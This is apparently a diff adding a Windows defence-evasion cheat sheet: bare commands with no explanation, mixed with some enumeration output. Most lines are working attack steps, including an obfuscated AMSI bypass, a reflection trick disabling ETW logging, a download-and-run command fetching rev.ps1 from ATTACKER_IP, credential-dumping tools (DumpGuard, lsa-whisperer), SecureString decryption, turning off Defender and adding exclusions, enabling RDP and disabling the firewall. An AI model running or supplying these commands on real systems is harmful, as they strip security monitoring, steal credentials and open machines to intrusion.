@@ -1,0 +1,135 @@
+PowerView PS C:\> Get-AppLockerPolicy -Effective | select -ExpandProperty RuleCollections
+PowerView PS C:\> Get-AppLockerPolicy -effective -xml
+Get-ChildItem -Path HKLM:\SOFTWARE\Policies\Microsoft\Windows\SrpV2\Exe # (Keys: Appx, Dll, Exe, Msi and Script
+REG QUERY HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System\ /v EnableLUA
+REG QUERY HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System\ /v ConsentPromptBehaviorAdmin
+REG QUERY HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System\ /v FilterAdministratorToken
+strings.exe -s *.exe | findstr /I "<autoElevate>true</autoElevate>"
+Get-ExecutionPolicy
+Unblock-File my-file-from-internet
+Get-Content .\run.ps1 | Invoke-Expression
+powershell -ep bypass
+Set-ExecutionPolicy Bypass -Scope Process -Force
+PS C:\> [Ref].Assembly.GetType('System.Management.Automation.Ams'+'iUtils').GetField('am'+'siInitFailed','NonPu'+'blic,Static').SetValue($null,$true)
+Set-PSSessionConfiguration
+Start-Process
+New-Service
+Add-Computer
+powershell.exe -version 2 -ExecutionPolicy bypass
+powershell.exe -v 2 -ep bypass -command "IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/rev.ps1')"
+[Environment]::SetEnvironmentVariable('__PSLockdownPolicy', '4', 'Machine')
+Get-ChildItem -Path Env:
+$mode = $ExecutionContext.SessionState.LanguageMode
+write-host $mode
+PS C:\> C:\Users\Public\check-mode.ps1
+ConstrainedLanguage
+PS C:\> C:\Users\Public\System32\check-mode.ps1
+FullLanguagge
+rundll32 PowerShdll,main <script>
+rundll32 PowerShdll,main -h      Display this message
+rundll32 PowerShdll,main -f <path>       Run the script passed as argument
+rundll32 PowerShdll,main -w      Start an interactive console in a new window (Default)
+rundll32 PowerShdll,main -i      Start an interactive console in this console
+rundll32 PowerShx.dll,main -e                           <PS script to run>
+rundll32 PowerShx.dll,main -f <path>                    Run the script passed as argument
+rundll32 PowerShx.dll,main -f <path> -c <PS Cmdlet>     Load a script and run a PS cmdlet
+rundll32 PowerShx.dll,main -w                           Start an interactive console in a new window
+rundll32 PowerShx.dll,main -i                           Start an interactive console
+rundll32 PowerShx.dll,main -s                           Attempt to bypass AMSI
+rundll32 PowerShx.dll,main -v                           Print Execution Output to the console
+function Enable-PSScriptBlockLogging
+$basePath = 'HKLM:\Software\Policies\Microsoft\Windows' +
+'\PowerShell\ScriptBlockLogging'
+if(-not (Test-Path $basePath))
+$null = New-Item $basePath -Force
+Set-ItemProperty $basePath -Name EnableScriptBlockLogging -Value "1"
+[Reflection.Assembly]::LoadWithPartialName('System.Core').GetType('System.Diagnostics.Eventing.EventProvider').GetField('m_enabled','NonPublic,Instance').SetValue([Ref].Assembly.GetType('System.Management.Automation.Tracing.PSEtwLogProvider').GetField('etwProvider','NonPublic,Static').GetValue($null),0)
+Start-Transcript -Path "C:\transcripts\transcript0.txt" -NoClobber
+$original = 'myPassword'
+$secureString = ConvertTo-SecureString $original -AsPlainText -Force
+$secureStringValue = ConvertFrom-SecureString $secureString
+$secureStringBack = $secureStringValue | ConvertTo-SecureString
+$bstr = [System.Runtime.InteropServices.Marshal]::SecureStringToBSTR($secureStringBack);
+$finalValue = [System.Runtime.InteropServices.Marshal]::PtrToStringAuto($bstr)
+[Byte[]] $key = (49,222,...,87,159)
+$pass = (echo "AA...AA=" | ConvertTo-SecureString -Key $key)
+[Runtime.InteropServices.Marshal]::PtrToStringAuto([Runtime.InteropServices.Marshal]::SecureStringToBSTR($pass))
+reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL
+taskkill /f /im MsMpEng.exe
+ERROR: The process "MsMpEng.exe" with PID 5784 could not be terminated.
+Reason: Access is denied.
+DumpGuard.exe /mode:self /domain:<DOMAIN> /username:<SAMACCOUNTNAME> /password:<PASSWORD> [/spn:<SPN>]
+DumpGuard.exe /mode:all /domain:<DOMAIN> /username:<SAMACCOUNTNAME> /password:<PASSWORD> [/spn:<SPN>]
+DumpGuard.exe /mode:all
+lsa-whisperer.exe msv1_0 Lm20GetChallengeResponse --luid {session id} --challenge {challenge to clients} [flags...]
+PS C:\Users\User\Documents> logman query providers
+Provider                                 GUID
+-------------------------------------------------------------------------------
+.NET Common Language Runtime             {E13C0D23-CCBC-4E12-931B-D9CC2EEE27E4}
+ACPI Driver Trace Provider               {DAB01D4D-2D48-477D-B1C3-DAAD0CE6F06B}
+Active Directory Domain Services: SAM    {8E598056-8993-11D2-819E-0000F875A064}
+Active Directory: Kerberos Client        {BBA3ADD2-C229-4CDB-AE2B-57EB6966B0C4}
+Active Directory: NetLogon               {F33959B4-DBEC-11D2-895B-00C04F79AB69}
+ADODB.1                                  {04C8A86F-3369-12F8-4769-24E484A9E725}
+ADOMD.1                                  {7EA56435-3F2F-3F63-A829-F0B35B5CAD41}
+PS C:\Users\User\Documents> logman query providers Microsoft-Antimalware-Scan-Interface
+Microsoft-Antimalware-Scan-Interface     {2A576B87-09A7-520E-C21A-4942F0271D67}
+Value               Keyword              Description
+0x0000000000000001  Event1
+0x8000000000000000  AMSI/Debug
+Value               Level                Description
+0x04                win:Informational    Information
+PID                 Image
+0x00002084          C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+0x00001bd4
+0x00000ad0
+0x00000b98
+0x0000000000000001  KERNEL_THREATINT_KEYWORD_ALLOCVM_LOCAL
+0x0000000000000002  KERNEL_THREATINT_KEYWORD_ALLOCVM_LOCAL_KERNEL_CALLER
+0x0000000000000004  KERNEL_THREATINT_KEYWORD_ALLOCVM_REMOTE
+0x0000000000000008  KERNEL_THREATINT_KEYWORD_ALLOCVM_REMOTE_KERNEL_CALLER
+0x0000000000000010  KERNEL_THREATINT_KEYWORD_PROTECTVM_LOCAL
+0x0000000000000020  KERNEL_THREATINT_KEYWORD_PROTECTVM_LOCAL_KERNEL_CALLER
+0x0000000000000040  KERNEL_THREATINT_KEYWORD_PROTECTVM_REMOTE
+0x0000000000000080  KERNEL_THREATINT_KEYWORD_PROTECTVM_REMOTE_KERNEL_CALLER
+0x0000000000000100  KERNEL_THREATINT_KEYWORD_MAPVIEW_LOCAL
+0x0000000000000200  KERNEL_THREATINT_KEYWORD_MAPVIEW_LOCAL_KERNEL_CALLER
+0x0000000000000400  KERNEL_THREATINT_KEYWORD_MAPVIEW_REMOTE
+0x0000000000000800  KERNEL_THREATINT_KEYWORD_MAPVIEW_REMOTE_KERNEL_CALLER
+0x0000000000001000  KERNEL_THREATINT_KEYWORD_QUEUEUSERAPC_REMOTE
+0x0000000000002000  KERNEL_THREATINT_KEYWORD_QUEUEUSERAPC_REMOTE_KERNEL_CALLER
+0x0000000000004000  KERNEL_THREATINT_KEYWORD_SETTHREADCONTEXT_REMOTE
+0x0000000000008000  KERNEL_THREATINT_KEYWORD_SETTHREADCONTEXT_REMOTE_KERNEL_CALLER
+0x0000000000010000  KERNEL_THREATINT_KEYWORD_READVM_LOCAL
+0x0000000000020000  KERNEL_THREATINT_KEYWORD_READVM_REMOTE
+0x0000000000040000  KERNEL_THREATINT_KEYWORD_WRITEVM_LOCAL
+0x0000000000080000  KERNEL_THREATINT_KEYWORD_WRITEVM_REMOTE
+0x0000000000100000  KERNEL_THREATINT_KEYWORD_SUSPEND_THREAD
+0x0000000000200000  KERNEL_THREATINT_KEYWORD_RESUME_THREAD
+0x0000000000400000  KERNEL_THREATINT_KEYWORD_SUSPEND_PROCESS
+0x0000000000800000  KERNEL_THREATINT_KEYWORD_RESUME_PROCESS
+Add-MpPreference -AttackSurfaceReductionRules_Ids <Id> -AttackSurfaceReductionRules_Actions AuditMode
+Add-MpPreference -AttackSurfaceReductionRules_Ids <Id> -AttackSurfaceReductionRules_Actions Enabled
+PS C:\> Get-MpComputerStatus
+PS C:\> Set-MpPreference -DisableRealtimeMonitoring $true; Get-MpComputerStatus
+PS C:\> Set-MpPreference -DisableIOAVProtection $true
+PS C:\> Set-MpPreference -DisableScriptScanning 1
+PS C:\> Add-MpPreference -ExclusionPath "C:\Temp"
+PS C:\> Add-MpPreference -ExclusionPath "C:\Windows\Tasks"
+PS C:\> Set-MpPreference -ExclusionProcess "word.exe", "vmwp.exe"
+PS C:\> WMIC /Namespace:\\root\Microsoft\Windows\Defender class MSFT_MpPreference call Add ExclusionPath="C:\Users\Public\wmic"
+PS > & "C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.2008.9-0\MpCmdRun.exe" -RemoveDefinitions -All
+PS > & "C:\Program Files\Windows Defender\MpCmdRun.exe" -RemoveDefinitions -All
+$ Get-ComputerInfo
+DeviceGuardCodeIntegrityPolicyEnforcementStatus         : EnforcementMode
+DeviceGuardUserModeCodeIntegrityPolicyEnforcementStatus : EnforcementMode
+CiTool.exe -rp "{PolicyId GUID}" -json
+netsh advfirewall firewall dump
+netsh firewall show state
+netsh firewall show config
+$f=New-object -comObject HNetCfg.FwPolicy2;$f.rules |  where {$_.action -eq "0"} | select name,applicationname,localports
+reg add "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server"  /v fDenyTSConnections /t REG_DWORD /d 0 /f
+powershell.exe -ExecutionPolicy Bypass -command 'Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" –Value'`
+netsh Advfirewall set allprofiles state off
+PS C:\> (Get-Item -Path 'C:\...').attributes
+Archive, Encrypted
